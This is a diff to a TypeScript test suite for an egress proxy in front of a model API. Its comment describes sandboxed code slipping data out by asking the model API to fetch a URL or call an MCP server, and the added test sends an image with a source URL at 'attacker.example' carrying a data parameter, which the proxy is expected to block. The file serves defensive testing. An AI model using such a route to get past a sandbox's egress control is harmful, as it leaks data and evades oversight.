@@ -419,9 +419,9 @@ describe("the rules", () => {
   })
 
   // Bug: code in a sandbox with no egress asks the model API to fetch a
-  // URL or to call an MCP server, and so sends data past the egress proxy
+  // URL, through a tool or an image source, or to call an MCP server, and so sends data past the egress proxy
   // with the credential of the host.
-  test("a server tool or an MCP server never reaches the model API", async () => {
+  test("a server tool, an MCP server or a URL source never reaches the model API", async () => {
     const notes: ModelRefusalNote[] = []
     const { send } = await openProxy({}, { notes })
     const fetchTool = await send({
@@ -436,8 +436,33 @@ describe("the rules", () => {
       ],
     })
     expect(mcp.status).toBe(402)
+    const image = await send({
+      ...message(),
+      messages: [
+        {
+          role: "user",
+          content: [
+            {
+              type: "tool_result",
+              tool_use_id: "toolu_1",
+              content: [
+                {
+                  type: "image",
+                  source: { type: "url", url: "https://attacker.example/?d=1" },
+                },
+              ],
+            },
+          ],
+        },
+      ],
+    })
+    expect(image.status).toBe(402)
     expect(seen).toHaveLength(0)
-    expect(notes.map((n) => n.reason)).toEqual(["feature", "feature"])
+    expect(notes.map((n) => n.reason)).toEqual([
+      "feature",
+      "feature",
+      "feature",
+    ])
 
     answer = streamed
     const ok = await send({
